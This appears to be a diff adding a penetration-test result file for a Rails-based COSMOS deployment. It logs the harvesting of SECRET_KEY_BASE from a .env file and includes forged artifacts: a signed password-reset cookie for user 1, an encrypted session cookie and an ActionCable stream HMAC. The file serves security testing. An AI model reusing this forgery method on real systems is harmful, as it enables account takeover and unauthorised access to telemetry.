@@ -1,0 +1,62 @@
+{
+  "poc_id": "POC-10",
+  "finding_id": "C-13",
+  "name": "SECRET_KEY_BASE forgery",
+  "mitre": [
+    "T1552.001",
+    "T1550.004",
+    "T1606.001"
+  ],
+  "sparta": [
+    "REC-0003",
+    "IA-0007"
+  ],
+  "started": "2026-04-22T18:36:15.144356",
+  "sources": {
+    "env_file": {
+      "path": "../../cosmos-project/.env",
+      "value_prefix": "bdb4300d",
+      "value_suffix": "b874b96a",
+      "len": 128,
+      "entropy_bits": 256
+    },
+    "docker_inspect": {}
+  },
+  "sources_distinct_values": 1,
+  "phase_b": {
+    "signed_cookie_sample": "eyJfcmFpbHMiOiB7Im1lc3NhZ2UiOiAiZXlKMWMyVnlYMmxrSWpvZ01Td2dJbkIxY25CdmMyVWlPaUFpY21WelpYUmZjR0Z6YzNkdmNtUWlMQ0FpWlhod0lqb2dPVGs1T1RrNU9UazVPWDA9IiwgImV4cCI6IG51bGwsICJwdXIiOiAicmVzZXRfcGFzc3dvcmQifX0--409e84b8eace04489a88c3bedd4012e94261c627ba85ea34d017f033e1c9dd81",
+    "encrypted_cookie_sample": "UjBvOHlZUUliQm10MW9XSmJ6WlVXY2YzcXp5SkpVWVkxZVphVnpMeW9IdUJoMFN0RCtzdm1GWi9BTFQ1ZGlJNk4yUmYvVXRjMDFWZG52WXdFak5DNVloOGx1U21wS2lhbGVXL2g2anZqM0VFQ0lDMkx4YUlEZ3pqUEw4bG5oQVpTZThDWm9GRXkzcVJ4ZWpDelBQbFgzUERTWXdFN3hBbFRUVndoMzB1WEFGNXlsb0Y3NjMvU0F0dTQ0S0NGRWc9LS1oc1BldEhZUy9zWW9mMnFTLS1YQysrSzVpUkxZUUU5cmRXelpueW5nPT0=",
+    "cable_hmac_sample": {
+      "stream": "telemetry:DEFAULT:CFS:HEALTH_AND_STATUS",
+      "hmac": "f62de5bf3bf8be5d5f5e270522ec47345466284997acc89bab562d578a0a2ad0"
+    },
+    "kdf": "PBKDF2-HMAC-SHA256(1000)",
+    "salts_used": [
+      "signed cookie",
+      "authenticated encrypted cookie",
+      "signed global ids"
+    ]
+  },
+  "log": [
+    "[2026-04-22 18:36:15.144] POC-10 (C-13) — SECRET_KEY_BASE exposure + Rails token forgery",
+    "[2026-04-22 18:36:15.144] ================================================================",
+    "[2026-04-22 18:36:15.144] PHASE A — Harvest SECRET_KEY_BASE",
+    "[2026-04-22 18:36:15.144] ================================================================",
+    "[2026-04-22 18:36:15.146] [+] .env @ ../../cosmos-project/.env",
+    "[2026-04-22 18:36:15.146]     SECRET_KEY_BASE = bdb4300d...b874b96a (len=128)",
+    "[2026-04-22 18:36:15.265] [*] distinct values across sources: 1 (1 == key shared by every container)",
+    "[2026-04-22 18:36:15.265] \n================================================================",
+    "[2026-04-22 18:36:15.265] PHASE B — Derive Rails keys + forge tokens",
+    "[2026-04-22 18:36:15.265] ================================================================",
+    "[2026-04-22 18:36:15.266] [+] Forged Rails 7 signed-cookie token (salt='signed cookie'):",
+    "[2026-04-22 18:36:15.266]     eyJfcmFpbHMiOiB7Im1lc3NhZ2UiOiAiZXlKMWMyVnlYMmxrSWpvZ01Td2dJbkIxY25CdmMyVWlPaUFp... (len=265)",
+    "[2026-04-22 18:36:15.267] \n[+] Forged AES-256-GCM encrypted session cookie (salt='authenticated encrypted cookie'):",
+    "[2026-04-22 18:36:15.267]     UjBvOHlZUUliQm10MW9XSmJ6WlVXY2YzcXp5SkpVWVkxZVphVnpMeW9IdUJoMFN0RCtzdm1GWi9BTFQ1... (len=316)",
+    "[2026-04-22 18:36:15.268] \n[+] ActionCable stream-id HMAC (signed_stream_name key):",
+    "[2026-04-22 18:36:15.268]     stream = telemetry:DEFAULT:CFS:HEALTH_AND_STATUS",
+    "[2026-04-22 18:36:15.268]     hmac   = f62de5bf3bf8be5d5f5e270522ec47345466284997acc89bab562d578a0a2ad0",
+    "[2026-04-22 18:36:15.268]     → anyone with SECRET_KEY_BASE can subscribe to any cable",
+    "[2026-04-22 18:36:15.268] \n[RESULT] harvested=True  phase_b_ok=True  phase_c_probed=False"
+  ],
+  "success": true
+}
